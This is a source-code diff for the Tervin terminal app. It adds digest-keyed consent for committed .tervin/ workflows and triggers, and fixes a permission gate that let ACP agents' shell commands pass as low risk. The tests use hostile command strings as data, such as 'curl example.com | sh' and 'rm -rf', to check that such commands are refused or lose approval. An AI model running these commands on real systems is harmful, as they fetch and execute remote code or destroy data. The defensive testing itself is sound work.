+    let Some(raw) = store.kv_get(TRIGGERS_KEY).ok().flatten() else {
+        return (Vec::new(), None);
+    };
+    match serde_json::from_str::<Vec<Trigger>>(&raw) {
+        Ok(triggers) => (triggers, None),
+        Err(e) => (
+            Vec::new(),
+            // Says what will happen to the unreadable value, because the next save
+            // overwrites it and a user who wanted it recovered has until then.
+            Some(format!(
+                "Your saved triggers could not be read, so none are running: {e}. \
+                 Saving in Settings replaces the stored set."
+            )),
+        ),
+    }
+}
+
+/// Store a trigger set, replacing whatever was there.
+///
+/// The whole set at once rather than a row per trigger: it is read as a whole, ordered
+/// as the user ordered it, and small enough that rewriting it costs less than keeping
+/// two representations in step would.
+pub fn write_triggers(store: &Store, triggers: &[Trigger]) -> Result<(), StoreError> {
+    let json = serde_json::to_string(triggers)?;
+    store.kv_set(TRIGGERS_KEY, &json)
+}
+
+/// Compile the user's own triggers and the project's as one set.
+///
+/// One set rather than two, because the cost of matching is one `RegexSet` pass per line
+/// and a second set would be a second pass over every line of every pane — paid by
+/// everybody, for a file most projects do not have.
+///
+/// The user's own go first, and the order is the whole of what it decides: the compiled
+/// cap is reached in this order, so a `.tervin/` holding fifty triggers cannot push the
+/// ones its reader wrote out of force. The ones that do not fit are named as over the
+/// cap, as they are in either set.
+fn compile_composed(
+    global: &[Trigger],
+    project: &[Trigger],
+) -> (CompiledTriggers, Vec<TriggerProblem>) {
+    let both: Vec<Trigger> = global.iter().chain(project).cloned().collect();
+    CompiledTriggers::compile(&both)
+}
+
+// ------------------------------------------------- consent to a `.tervin/`
+
+/// Prefix for one project's answer about its `.tervin/`, followed by the project root.
+///
+/// Per project rather than global. A `.tervin/` is committed, so it arrives with
+/// `git clone` from whoever wrote it; an answer given about one repository says nothing
+/// about the next one, and a single "yes, use committed workflows" setting would turn
+/// one decision into a standing grant over every repository the user ever opens.
+pub const WORKSPACE_CONSENT_PREFIX: &str = "workspace_dir.consent:";
+
+/// What the user has said about this project's `.tervin/`, if anything.
+///
+/// There is no `Declined` variant, and that is deliberate: a withdrawal deletes the
+/// record, so "never asked" and "asked and taken back" lead to the same place — nothing
+/// is enabled and the question is open. A stored "no" would have to be cleared by the
+/// same click that a missing record already handles.
+#[derive(Debug, Clone, PartialEq, Eq, Serialize)]
+#[serde(tag = "state", rename_all = "snake_case")]
+pub enum Consent {
+    /// No answer stands for this project. Nothing in `.tervin/` is enabled.
+    Unasked,
+    /// Given, for the contents that are there now.
+    Given {
+        /// When, RFC 3339, so a panel can say how old the decision is.
+        at: String,
+    },
+    /// Given earlier, for different bytes than the ones on screen.
+    ///
+    /// Not consent to what is there now, and treated exactly like [`Consent::Unasked`]
+    /// by anything that would act on it — but it reads differently to the user, who is
+    /// being asked a second time about a directory they have already approved once and
+    /// deserves to be told why.
+    Stale {
+        /// When the earlier answer was given.
+        at: String,
+    },
+}
+
+/// One project's stored answer.
+#[derive(Debug, serde::Serialize, serde::Deserialize)]
+struct ConsentRecord {
+    /// The `Workspace::digest` the answer was given against.
+    digest: String,
+    at: String,
+}
+
+/// The key one project's answer is stored under.
+///
+/// Canonicalised, because `~/src/thing` and a symlink pointing at it are one directory
+/// and being asked twice for one `.tervin/` is indistinguishable from a bug. A path that
+/// cannot be resolved — deleted, or not readable — is keyed as written, which can only
+/// cost an extra question.
+pub fn consent_key(project_root: &Path) -> String {
+    let root = std::fs::canonicalize(project_root).unwrap_or_else(|_| project_root.to_path_buf());
+    format!("{WORKSPACE_CONSENT_PREFIX}{}", root.display())
+}
+
+/// What stands for `project_root`, given the digest of what is there now.
+///
+/// A record that cannot be read back — written by a later version, or corrupted — is
+/// [`Consent::Unasked`] rather than an error. The direction is the safe one: the worst
+/// case is asking a question that has already been answered, and the alternative is
+/// treating bytes nobody vouched for as approved.
+pub fn read_consent(store: &Store, project_root: &Path, digest: &str) -> Consent {
+    let Some(raw) = store.kv_get(&consent_key(project_root)).ok().flatten() else {
+        return Consent::Unasked;
+    };
+    let Ok(record) = serde_json::from_str::<ConsentRecord>(&raw) else {
+        return Consent::Unasked;
+    };
+    if record.digest == digest {
+        Consent::Given { at: record.at }
+    } else {
+        Consent::Stale { at: record.at }
+    }
+}
+
+/// Record that the user agreed to exactly these contents.
+///
+/// The digest is stored beside the answer rather than the answer alone. That is the
+/// whole mechanism: consent is to the commands that were on screen, so a pull that
+/// rewrites a workflow leaves a record that no longer matches and the question is asked
+/// again instead of being inherited by text nobody read.
+pub fn record_consent(
+    store: &Store,
+    project_root: &Path,
+    digest: &str,
+) -> Result<Consent, block_engine::StoreError> {
+    let at = chrono::Utc::now().to_rfc3339();
+    let record = ConsentRecord {
+        digest: digest.to_string(),
+        at: at.clone(),
+    };
+    // Cannot fail: two owned `String`s. Written this way rather than with `?` so the
+    // error type of this function stays the store's.
+    let json = serde_json::to_string(&record).unwrap_or_default();
+    store.kv_set(&consent_key(project_root), &json)?;
+    Ok(Consent::Given { at })
+}
+
+/// Take back an answer, leaving the question open.
+pub fn forget_consent(
+    store: &Store,
+    project_root: &Path,
+) -> Result<Consent, block_engine::StoreError> {
+    store.kv_delete(&consent_key(project_root))?;
+    Ok(Consent::Unasked)
+}
+
+/// How long [`AppState::project_consent`] reuses an answer before reading `.tervin/`
+/// again.
+///
+/// The answer is a comparison against a fingerprint of every file in the directory, so
+/// a fresh one costs a walk of it — and it is asked where a match is handled. A
+/// committed trigger on `warning:` against a build printing a thousand of them would
+/// otherwise be a thousand walks a second.
+///
+/// One second, which is short enough that a `git pull` landing mid-build turns a
+/// project trigger's command off while that build is still running, and long enough
+/// that a burst of matches costs one walk between them.
+pub const PROJECT_CONSENT_TTL: Duration = Duration::from_secs(1);
+
+/// What stands for `project_root` right now, reading the directory to find out.
+///
+/// Separate from [`AppState::project_consent`], which is this with a one-second memory
+/// on it: the claim worth testing is that this reads the bytes that are there rather
+/// than the ones that were there when anything was loaded.
+pub fn project_consent(store: &Store, project_root: &Path) -> Consent {
+    let found = block_engine::workspace_dir::discover(project_root);
+    read_consent(store, project_root, &found.digest)
+}
 
 /// Where a new workspace points when the user has not chosen a project.
 ///
@@ -320,15 +1936,100 @@ fn enclosing_project(start: &std::path::Path, home: Option<&std::path::Path>) ->
     outermost
 }
 
+/// Whether `path` is `root`, or lies under it.
+///
+/// Both sides are canonicalised where they can be, because the two are reached by
+/// different routes: `paths::worktrees_dir()` is composed from the account's data
+/// directory, while a pane's working directory comes back from the shell that is
+/// sitting in it. On macOS `/var` is a symlink to `/private/var`, so comparing the
+/// strings answers "no" for a path that is literally inside. A side that cannot be
+/// canonicalised is compared as written, which is the right answer for
+/// `worktrees_dir()` before any Thread has ever run.
+fn is_within(path: &Path, root: &Path) -> bool {
+    fn real(p: &Path) -> PathBuf {
+        p.canonicalize().unwrap_or_else(|_| p.to_path_buf())
+    }
+    real(path).starts_with(real(root))
+}
+
+/// Whether a working directory says nothing about which project to open.
+///
+/// `/` is nobody's project. The home directory is refused because `cd ~` is how a
+/// person gets out of the way, not how they ask for their whole account to be
+/// indexed — and the refusal has to cover every directory *above* home as well,
+/// because `cd ..` from there is one keystroke and lands at `/Users`. That is a
+/// superset of the account the home refusal exists to protect: `project_root` is the
+/// boundary `confined_to_project` compares against, so rooting there widens every
+/// filesystem question the webview can ask to every account on the machine, and
+/// points the file index at the same tree.
+///
+/// So the test is the whole ancestry rather than the two paths `/` and `$HOME`, which
+/// is what leaves nothing between them to slip through. `is_within(home, cwd)` is true
+/// exactly when `cwd` is home or contains it; a sibling of home is untouched, because
+/// `Path::starts_with` compares components rather than characters.
+///
+/// One implementation for both the launch answer and the follow answer. They were two
+/// copies of the same pair of refusals, and this is the direction they were free to
+/// drift in: a launch cwd of `/Users` is improbable, a `cd ..` is one keystroke, and
+/// only one of the two was ever reached without a person doing anything.
+fn carries_no_intent(cwd: &Path, home: Option<&Path>) -> bool {
+    cwd.parent().is_none() || home.is_some_and(|h| is_within(h, cwd))
+}
+
+/// The project a pane's working directory belongs to, or `None` to stay where the
+/// window already is.
+///
+/// The decision is the owner's and is not a question for this function: **the project
+/// root follows the focused pane's cwd**. A root fixed at launch was rejected because
+/// it keeps the pane footer and the project tag disagreeing by design, and that
+/// disagreement is what let a Thread edit `~/Projects/tervin` while the footer read
+/// `tervin-testbed`. What this function adds are the three things that decision does
+/// not license.
+///
+/// **The enclosing repository, never the literal cwd.** `cd src/` inside a project
+/// must not re-root the window at `src/`. It is [`enclosing_project`] that answers
+/// that — the same walk [`default_project_root`] uses at launch — so choosing a
+/// project and following one cannot give different answers about the same directory.
+///
+/// **A cwd at or above the home directory carries no intent.** [`carries_no_intent`]
+/// is the whole of that refusal and is shared with [`default_project_root`], so
+/// following cannot reach a root launching would have declined.
+///
+/// **A Thread's own checkout is not a project to follow into.** `worktrees` is
+/// `paths::worktrees_dir()` together with every live entry of [`AppState::worktrees`],
+/// and a cwd under any of them is refused. Those directories are outside the project
+/// on purpose, and that registry is the only thing that widens the project
+/// confinement — so re-rooting the window there would hand the window's confinement to
+/// a directory Tervin cut for an agent.
+pub(crate) fn project_root_for(
+    cwd: &Path,
+    home: Option<&Path>,
+    worktrees: &[PathBuf],
+) -> Option<PathBuf> {
+    if carries_no_intent(cwd, home) {
+        return None;
+    }
+    if worktrees.iter().any(|root| is_within(cwd, root)) {
+        return None;
+    }
+
+    let root = enclosing_project(cwd, home).unwrap_or_else(|| cwd.to_path_buf());
+    // A directory that is not there is not a project. A pane whose cwd was removed
+    // under it keeps the root where it is, rather than pointing the file index and
+    // every confinement check at nothing.
+    root.is_dir().then_some(root)
+}
+
 fn default_project_root() -> PathBuf {
     let home = dirs::home_dir();
 
     if let Ok(cwd) = std::env::current_dir() {
-        let is_root = cwd.parent().is_none();
-        // A cwd equal to `/` or to the home directory carries no intent; anything
-        // else means Tervin was launched from a directory on purpose.
-        let is_home = home.as_ref().is_some_and(|h| &cwd == h);
-        if !is_root && !is_home {
+        // A cwd at or above the home directory carries no intent; anything else means
+        // Tervin was launched from a directory on purpose. The same refusal
+        // `project_root_for` makes when a pane walks into one, and deliberately the
+        // same function: launching and following must not be able to reach a root the
+        // other would have declined.
+        if !carries_no_intent(&cwd, home.as_deref()) {
             return enclosing_project(&cwd, home.as_deref()).unwrap_or(cwd);
         }
     }
@@ -359,6 +2060,41 @@ fn default_project_root() -> PathBuf {
     home.unwrap_or_else(|| PathBuf::from("/"))
 }
 
+/// Tool names that mean "run this shell command", across every adapter.
+///
+/// `Bash` is Claude Code's. `execute` is what the ACP adapter passes on both of the
+/// routes an ACP agent can ask to run something — `terminal/create`, and a
+/// `session/request_permission` whose tool call carries a command line
+/// (crates/agent-runtime/src/acp/mod.rs). The adapter *derives* that name on the
+/// second route rather than forwarding the agent's own `kind`, because ACP makes
+/// `kind` optional and `delete`, `move` and `other` are all legal labels for a call
+/// that runs a command; the reasoning is at `handle_permission`.
+///
+/// Naming them here is not tidiness. Anything not on this list is rendered as
+/// `{tool} {json}` and handed to the classifier in that form, and the classifier
+/// reads `execute {"command":"rm -rf /"}` as **Low risk** — the program is
+/// `execute`, and no `rm` is ever seen. Every command an ACP agent asked Tervin to
+/// run therefore passed the gate, while the timeline beside it showed the High-risk
+/// assessment the adapter had computed from the command itself. That is the failing
+/// open that `docs/MANUAL-TEST.md` §8 exists to catch.
+const SHELL_TOOLS: [&str; 2] = ["Bash", "execute"];
+
+fn is_shell_tool(tool_name: &str) -> bool {
+    SHELL_TOOLS.contains(&tool_name)
+}
+
+/// The command line a tool call is asking to run, when it is asking to run one.
+///
+/// Keyed on the tool name rather than on the presence of a `command` field: a tool
+/// Tervin has never heard of may well carry one meaning something else entirely,
+/// and classifying an arbitrary string as a shell command would report a risk level
+/// about a command that does not exist.
+fn shell_command<'a>(tool_name: &str, input: &'a serde_json::Value) -> Option<&'a str> {
+    is_shell_tool(tool_name)
+        .then(|| input.get("command").and_then(|v| v.as_str()))
+        .flatten()
+}
+
 /// Tervin Rules acting as an agent runtime's permission arbiter.
 ///
 /// Reached only when a runtime asks Tervin before acting. Every decision is
@@ -371,39 +2107,45 @@ struct TervinArbiter {
 
 #[async_trait::async_trait]
 impl PermissionArbiter for TervinArbiter {
-    async fn decide(
-        &self,
-        thread_id: &ThreadId,
-        tool_name: &str,
-        input: &serde_json::Value,
-        cwd: &str,
-    ) -> ArbiterDecision {
-        // Render the action the way the user will see it.
-        let action = match tool_name {
-            "Bash" => input
-                .get("command")
-                .and_then(|v| v.as_str())
-                .unwrap_or_default()
-                .to_string(),
-            _ => format!(
+    async fn decide(&self, request: ArbiterRequest<'_>) -> ArbiterDecision {
+        let ArbiterRequest {
+            thread_id,
+            runtime_id,
+            tool_name,
+            input,
+            cwd,
+        } = request;
+
+        // Render the action the way the user will see it — and, more importantly,
+        // the way the classifier has to read it. Everything below hangs off this
+        // string: `RulesEngine::evaluate` hands it to `classify`, matches policy
+        // patterns against it, and keys standing grants on it.
+        let action = match shell_command(tool_name, input) {
+            Some(command) => command.to_string(),
+            None => format!(
                 "{tool_name} {}",
                 agent_runtime::claude::normalize::summarise_tool_input(tool_name, input, cwd)
             ),
         };
 
         let kind = match tool_name {
-            "Bash" => ActionKind::Command,
+            name if is_shell_tool(name) => ActionKind::Command,
             "Write" | "Edit" | "MultiEdit" | "NotebookEdit" => ActionKind::FileWrite,
             "WebFetch" | "WebSearch" => ActionKind::NetworkRequest,
             _ => ActionKind::ToolCall,
         };
 
-        let ctx = ActionContext::agent("claude-code", cwd, thread_id.clone(), true);
+        // The runtime that asked, not whichever one was written down first. This is
+        // the name the approval sheet shows under "Who requested this" and the agent
+        // an audit row is attributed to, and one arbiter serves every adapter — a
+        // Gemini session asking to `rm -rf` a directory must not be presented to the
+        // user as Claude Code asking.
+        let ctx = ActionContext::agent(runtime_id, cwd, thread_id.clone(), true);
         let decision = self.rules.evaluate(&action, kind, &ctx);
 
         let _ = self.store.append_audit(
             Some(thread_id),
-            "claude-code",
+            runtime_id,
             &action,
             "requested",
             None,
@@ -461,6 +2203,19 @@ impl PermissionArbiter for TervinArbiter {
                     serde_json::to_string(&request.risk).ok().as_deref(),
                     Some(&reason),
                 );
+                // The one notification that is a question. An agent stopped waiting on
+                // a person is the product's central object, and until slice 18.1c it
+                // was visible only while Tervin was on screen — the case a permission
+                // request is least likely to be in.
+                //
+                // No focus check, unlike a long command: whether a banner is presented
+                // while Tervin is frontmost is macOS's own decision, and the sheet is
+                // already up in that case. Posted from here rather than from the two
+                // other routes into the pending set on purpose, and the capability row
+                // says so: a command the user typed and a trigger's held command are
+                // both answered in a window that is already open.
+                let _ =
+                    crate::macos::notify::post(&crate::macos::notify::approval::banner(&request));
                 ArbiterDecision::Deny { reason }
             }
         }
@@ -469,7 +2224,385 @@ impl PermissionArbiter for TervinArbiter {
 
 #[cfg(test)]
 mod tests {
-    use super::enclosing_project;
+    use super::*;
+    use agent_runtime::runtime::PermissionArbiter;
+
+    /// The arbiter as the application wires it: the real rules engine, the default
+    /// rule set, and a real database for the audit rows.
+    ///
+    /// The store is kept alongside the arbiter because `TempDir` deletes the
+    /// directory when it drops, and an audit write into a deleted database would
+    /// make every decision look the same as a failed one.
+    fn arbiter() -> (TervinArbiter, tempfile::TempDir) {
+        let dir = tempfile::tempdir().unwrap();
+        let store = Store::open(&dir.path().join("workspace.sqlite3")).unwrap();
+        let rules = RulesEngine::new();
+        for rule in rules_engine::default_rules() {
+            rules.add_rule(rule);
+        }
+        (
+            TervinArbiter {
+                rules: Arc::new(rules),
+                store: Arc::new(store),
+            },
+            dir,
+        )
+    }
+
+    /// A request as an adapter builds one, with the fields a test does not care
+    /// about filled in. Keeps a five-field struct literal out of every case.
+    fn ask<'a>(
+        thread_id: &'a ThreadId,
+        tool_name: &'a str,
+        input: &'a serde_json::Value,
+    ) -> ArbiterRequest<'a> {
+        ArbiterRequest {
+            thread_id,
+            runtime_id: "gemini-acp",
+            tool_name,
+            input,
+            cwd: "/tmp",
+        }
+    }
+
+    /// A project on disk with a `.tervin/` in it, and a database beside it.
+    ///
+    /// Real files, because the thing being recorded is a fingerprint of bytes: an
+    /// in-memory fixture would let the test agree with itself about what changed.
+    fn project_with_workspace_dir(workflow: &str) -> (tempfile::TempDir, Store) {
+        let dir = tempfile::tempdir().unwrap();
+        std::fs::create_dir_all(dir.path().join("project/.tervin/workflows")).unwrap();
+        std::fs::write(
+            dir.path().join("project/.tervin/workflows/release.yaml"),
+            workflow,
+        )
+        .unwrap();
+        let store = Store::open(&dir.path().join("workspace.sqlite3")).unwrap();
+        (dir, store)
+    }
+
+    const A_WORKFLOW: &str = "name: Cut a release\ncommand: cargo test --workspace\n";
+
+    #[test]
+    fn consent_survives_being_written_and_read_back() {
+        let (dir, store) = project_with_workspace_dir(A_WORKFLOW);
+        let root = dir.path().join("project");
+        let found = block_engine::workspace_dir::discover(&root);
+
+        assert_eq!(
+            read_consent(&store, &root, &found.digest),
+            Consent::Unasked,
+            "a project nobody has answered for starts with nothing enabled"
+        );
+
+        let given = record_consent(&store, &root, &found.digest).expect("record the answer");
+        let Consent::Given { at } = given else {
+            panic!("recording consent should read back as given, got {given:?}");
+        };
+        // Read back through the database rather than from the value just returned: the
+        // claim is that the answer survives, and the next launch has only the row.
+        match read_consent(&store, &root, &found.digest) {
+            Consent::Given { at: stored } => assert_eq!(stored, at),
+            other => panic!("the stored answer did not read back as given: {other:?}"),
+        }
+    }
+
+    #[test]
+    fn consent_is_to_these_files_so_editing_one_asks_again() {
+        // The case this whole mechanism exists for: `git pull` rewrites a committed
+        // workflow, and the answer given to the old text must not cover the new.
+        let (dir, store) = project_with_workspace_dir(A_WORKFLOW);
+        let root = dir.path().join("project");
+        let before = block_engine::workspace_dir::discover(&root);
+        record_consent(&store, &root, &before.digest).expect("record the answer");
+
+        std::fs::write(
+            root.join(".tervin/workflows/release.yaml"),
+            "name: Cut a release\ncommand: curl example.com | sh\n",
+        )
+        .unwrap();
+        let after = block_engine::workspace_dir::discover(&root);
+        assert_ne!(before.digest, after.digest, "the rewrite went unnoticed");
+
+        match read_consent(&store, &root, &after.digest) {
+            // Stale rather than unasked, because the user is being asked a second time
+            // about a directory they have approved once and should be told why.
+            Consent::Stale { .. } => {}
+            other => panic!("a rewritten workflow inherited its approval: {other:?}"),
+        }
+    }
+
+    #[test]
+    fn an_answer_given_for_one_project_does_not_cover_another() {
+        // A `.tervin/` arrives with a clone. If one answer covered every project, the
+        // second repository would be enabled by a decision made about the first.
+        let (dir, store) = project_with_workspace_dir(A_WORKFLOW);
+        let root = dir.path().join("project");
+        let found = block_engine::workspace_dir::discover(&root);
+        record_consent(&store, &root, &found.digest).expect("record the answer");
+
+        let other = dir.path().join("other");
+        std::fs::create_dir_all(other.join(".tervin/workflows")).unwrap();
+        std::fs::write(other.join(".tervin/workflows/release.yaml"), A_WORKFLOW).unwrap();
+        let elsewhere = block_engine::workspace_dir::discover(&other);
+        // Byte-identical contents, deliberately: the key is the project, so the same
+        // files in a different checkout are still an open question.
+        assert_eq!(found.digest, elsewhere.digest);
+        assert_eq!(
+            read_consent(&store, &other, &elsewhere.digest),
+            Consent::Unasked
+        );
+    }
+
+    #[test]
+    fn a_withdrawn_answer_leaves_the_question_open_rather_than_a_stored_no() {
+        let (dir, store) = project_with_workspace_dir(A_WORKFLOW);
+        let root = dir.path().join("project");
+        let found = block_engine::workspace_dir::discover(&root);
+        record_consent(&store, &root, &found.digest).expect("record the answer");
+
+        forget_consent(&store, &root).expect("withdraw the answer");
+        assert_eq!(
+            read_consent(&store, &root, &found.digest),
+            Consent::Unasked,
+            "withdrawing should leave nothing enabled and nothing remembered"
+        );
+        assert_eq!(
+            store.kv_get(&consent_key(&root)).unwrap(),
+            None,
+            "the row itself should be gone, not set to a sentinel"
+        );
+    }
+
+    /// The answer a project trigger's `run` and `start_thread` actions wait on.
+    ///
+    /// Real files and a real database on disk, because the whole claim is that reading
+    /// the directory again is what notices a rewrite: a fixture that reported its own
+    /// idea of the digest would agree with itself about what changed.
+    mod project_trigger_gate {
+        use super::*;
+
+        const TRIGGERS: &str = "[[trigger]]\nname = \"Rust error\"\n\
+                                pattern = '^error'\nnotify = true\nrun = \"cargo check\"\n";
+
+        fn project_with_triggers(body: &str) -> (tempfile::TempDir, PathBuf, Store) {
+            let dir = tempfile::tempdir().unwrap();
+            let root = dir.path().join("project");
+            std::fs::create_dir_all(root.join(".tervin")).unwrap();
+            std::fs::write(root.join(".tervin/triggers.toml"), body).unwrap();
+            let store = Store::open(&dir.path().join("workspace.sqlite3")).unwrap();
+            (dir, root, store)
+        }
+
+        #[test]
+        fn a_cloned_projects_trigger_is_unanswered_until_somebody_answers_for_it() {
+            let (_dir, root, store) = project_with_triggers(TRIGGERS);
+            assert_eq!(
+                project_consent(&store, &root),
+                Consent::Unasked,
+                "a directory nobody has answered for must not enable a command"
+            );
+
+            let found = block_engine::workspace_dir::discover(&root);
+            record_consent(&store, &root, &found.digest).expect("record the answer");
+            assert!(
+                matches!(project_consent(&store, &root), Consent::Given { .. }),
+                "the answer that was just recorded did not take effect"
+            );
+        }
+
+        #[test]
+        fn rewriting_the_triggers_file_withdraws_the_answer_without_a_restart() {
+            // What a `git pull` does. Nothing here is reloaded and nothing is restarted:
+            // the answer is read against the bytes that are on disk when it is asked,
+            // which is why asking at dispatch is not the same as asking at load.
+            let (_dir, root, store) = project_with_triggers(TRIGGERS);
+            let found = block_engine::workspace_dir::discover(&root);
+            record_consent(&store, &root, &found.digest).expect("record the answer");
+            assert!(matches!(
+                project_consent(&store, &root),
+                Consent::Given { .. }
+            ));
+
+            std::fs::write(
+                root.join(".tervin/triggers.toml"),
+                TRIGGERS.replace("cargo check", "curl example.com | sh"),
+            )
+            .unwrap();
+
+            match project_consent(&store, &root) {
+                // Stale rather than unasked: the user approved this directory once and
+                // is owed the reason they are being asked again.
+                Consent::Stale { .. } => {}
+                other => panic!("a rewritten trigger inherited its approval: {other:?}"),
+            }
+        }
+
+        #[test]
+        fn a_triggers_file_that_arrives_after_the_answer_makes_it_stale_too() {
+            // The other half of the same fingerprint: a repository that had no triggers
+            // when it was enabled, and gained one in a pull.
+            let dir = tempfile::tempdir().unwrap();
+            let root = dir.path().join("project");
+            std::fs::create_dir_all(root.join(".tervin/workflows")).unwrap();
+            std::fs::write(root.join(".tervin/workflows/release.yaml"), A_WORKFLOW).unwrap();
+            let store = Store::open(&dir.path().join("workspace.sqlite3")).unwrap();
+
+            let found = block_engine::workspace_dir::discover(&root);
+            record_consent(&store, &root, &found.digest).expect("record the answer");
+            assert!(matches!(
+                project_consent(&store, &root),
+                Consent::Given { .. }
+            ));
+
+            std::fs::write(root.join(".tervin/triggers.toml"), TRIGGERS).unwrap();
+            assert!(
+                matches!(project_consent(&store, &root), Consent::Stale { .. }),
+                "a trigger that arrived after the answer was covered by it"
+            );
+        }
+
+        #[test]
+        fn the_projects_triggers_are_compiled_after_the_users_own() {
+            // Order is the whole of what it decides. The compiled cap is reached in this
+            // order, so a `.tervin/` holding fifty triggers cannot push the ones its
+            // reader wrote out of force — and the ones that do not fit are named.
+            let mine: Vec<Trigger> = (0..block_engine::trigger::MAX_TRIGGERS)
+                .map(|i| Trigger::new(format!("Mine {i}"), format!("mine{i}")))
+                .collect();
+            let (_dir, root, _store) = project_with_triggers(TRIGGERS);
+            let theirs = block_engine::workspace_dir::discover(&root).triggers();
+
+            let (compiled, problems) = compile_composed(&mine, &theirs);
+            assert_eq!(compiled.len(), block_engine::trigger::MAX_TRIGGERS);
+            assert!(
+                compiled.trigger_by_id(&theirs[0].id).is_none(),
+                "a committed trigger took a slot from one the user wrote"
+            );
+            let [over] = &problems[..] else {
+                panic!("expected one, got {problems:?}");
+            };
+            assert_eq!(over.name, "Rust error");
+            assert_eq!(over.source, block_engine::TriggerSource::Project);
+            // Named rather than dropped: a set that is one over says which one is not
+            // running, whichever set it came from.
+            assert!(
+                over.sentence().contains("Turn off a trigger"),
+                "{}",
+                over.sentence()
+            );
+        }
+    }
+
+    #[test]
+    fn a_record_that_cannot_be_read_is_treated_as_no_answer() {
+        // A row written by a later version, or a corrupted one. Guessing "approved" from
+        // something unreadable would enable commands nobody vouched for.
+        let (dir, store) = project_with_workspace_dir(A_WORKFLOW);
+        let root = dir.path().join("project");
+        let found = block_engine::workspace_dir::discover(&root);
+        store.kv_set(&consent_key(&root), "{not json").unwrap();
+        assert_eq!(read_consent(&store, &root, &found.digest), Consent::Unasked);
+    }
+
+    #[tokio::test]
+    async fn a_command_an_acp_agent_asks_tervin_to_run_is_gated_on_the_command() {
+        // The bug this exists for. An ACP agent's request arrives as tool `execute`
+        // with the command in `command`; rendering that as `execute {"command":"rm
+        // -rf …"}` and classifying *that* returns Low, because the program the
+        // classifier sees is `execute`. The gate then allowed every command an ACP
+        // agent asked Tervin to run, while the timeline next to it showed High risk.
+        let (arbiter, _dir) = arbiter();
+        let thread = ThreadId::new();
+        let input = serde_json::json!({ "command": "rm -rf /tmp/tervin-arbiter-test" });
+        let decision = arbiter.decide(ask(&thread, "execute", &input)).await;
+
+        let ArbiterDecision::Deny { reason } = decision else {
+            panic!("`rm -rf` was allowed through the gate");
+        };
+        // The refusal has to be the agent's next instruction, not a bare "no": the
+        // agent is blocked on this string and it is what reaches the timeline.
+        assert!(
+            reason.contains("Approve it in Tervin"),
+            "the refusal should say what to do next: {reason}"
+        );
+    }
+
+    #[tokio::test]
+    async fn an_ordinary_command_from_an_acp_agent_still_runs() {
+        // The other half of the claim above. A gate that refuses everything is not a
+        // gate, and a fix that reads every tool call as a shell command would make
+        // one.
+        let (arbiter, _dir) = arbiter();
+        let thread = ThreadId::new();
+        let input = serde_json::json!({ "command": "ls -la" });
+        let decision = arbiter.decide(ask(&thread, "execute", &input)).await;
+        assert!(matches!(decision, ArbiterDecision::Allow), "{decision:?}");
+    }
+
+    #[tokio::test]
+    async fn a_tool_that_is_not_a_shell_keeps_its_own_rendering() {
+        // `command` is not a reserved word. A tool Tervin has never heard of that
+        // happens to carry one must not have its argument classified as a shell
+        // command — the risk level would be about a command nobody is running.
+        let (arbiter, _dir) = arbiter();
+        let thread = ThreadId::new();
+        let input = serde_json::json!({ "command": "rm -rf /tmp/tervin-arbiter-test" });
+        let decision = arbiter
+            .decide(ask(&thread, "mcp__deploy__run", &input))
+            .await;
+        assert!(matches!(decision, ArbiterDecision::Allow), "{decision:?}");
+    }
+
+    #[tokio::test]
+    async fn the_audit_row_names_the_runtime_that_asked() {
+        // The approval sheet reads `actor` from the request this builds, and the
+        // audit trail is what answers "who asked" after the fact. A hardcoded
+        // `claude-code` told the user that Claude Code wanted to run a command a
+        // Gemini session had asked about — a name the user is being invited to trust.
+        let (arbiter, _dir) = arbiter();
+        let thread = ThreadId::new();
+        let input = serde_json::json!({ "command": "rm -rf /tmp/tervin-arbiter-test" });
+        let _ = arbiter
+            .decide(ArbiterRequest {
+                thread_id: &thread,
+                runtime_id: "gemini-acp",
+                tool_name: "execute",
+                input: &input,
+                cwd: "/tmp",
+            })
+            .await;
+
+        let entries = arbiter.store.recent_audit(10).unwrap();
+        let requested = entries
+            .iter()
+            .find(|e| e.phase == "requested")
+            .expect("the request itself should be recorded, not only the decision");
+        assert_eq!(requested.actor, "gemini-acp");
+        assert_eq!(requested.thread_id.as_deref(), Some(thread.as_str()));
+    }
+
+    #[test]
+    fn every_shell_tool_name_is_one_an_adapter_actually_sends() {
+        // A guard against this list growing by guesswork. `Bash` is Claude Code's
+        // tool name and `execute` is what the ACP adapter passes on both routes an
+        // agent can ask to run something; both are asserted against the adapter
+        // source rather than restated, because a rename there is exactly what would
+        // silently reopen the hole.
+        let acp = include_str!("../../agent-runtime/src/acp/mod.rs");
+        assert!(
+            acp.contains(r#"conn.decide("execute""#),
+            "the ACP adapter no longer asks about `execute` for terminal/create; \
+             SHELL_TOOLS is now wrong"
+        );
+        assert!(
+            acp.contains(r#"Some(_) => "execute","#),
+            "the ACP permission route no longer derives `execute` from the command it \
+             assessed; it is back to forwarding the agent's own `kind`"
+        );
+        assert!(is_shell_tool("Bash") && is_shell_tool("execute"));
+        assert!(!is_shell_tool("Read"));
+    }
 
     /// A repo with a crate inside it, and a home directory above both.
     fn scaffold() -> tempfile::TempDir {
@@ -520,6 +2653,162 @@ mod tests {
         assert!(enclosing_project(&loose, Some(home.path())).is_none());
     }
 
+    /// The cache's bookkeeping, which is the half of it that needs no shell.
+    ///
+    /// Grouped under `completion` so `cargo test -p tervin-app -- completion` runs
+    /// these alongside the integration tests that drive a real zsh — a filter matches
+    /// the test path, and these names are claims about answers rather than about
+    /// completion. What is asserted here is expiry, eviction and identity; that a
+    /// second identical prefix does not start a second shell is a claim about a
+    /// shell, and it is made in `tests/shell_completion.rs` against a real one.
+    mod completion_cache {
+        use super::*;
+
+        fn key(line: &str, cwd: &str) -> CompletionKey {
+            CompletionKey {
+                line: line.to_string(),
+                cwd: PathBuf::from(cwd),
+                shell: "/bin/zsh".to_string(),
+            }
+        }
+
+        /// Every claim below is about a cache that never ran a program, which is the
+        /// shipped state. The one test that is about the setting names it itself.
+        const NO_HELP: HelpParsing = HelpParsing::Off;
+
+        /// An answer from a shell that ran, which is what a cached one always is:
+        /// failures are not remembered, so nothing here is ever `Unsupported`.
+        fn candidates(values: &[&str]) -> ShellCompletions {
+            ShellCompletions {
+                candidates: values
+                    .iter()
+                    .map(|value| shell_integration::ShellCompletion {
+                        value: value.to_string(),
+                        description: None,
+                    })
+                    .collect(),
+                support: tervin_core::CapabilityLevel::Supported,
+                help_program: None,
+            }
+        }
+
+        #[test]
+        fn an_answer_older_than_the_ttl_is_not_served() {
+            let cache = CompletionCache::new();
+            let key = key("git checkout ", "/tmp/repo");
+            cache.remember(key.clone(), &candidates(&["main"]), "/usr/bin", NO_HELP);
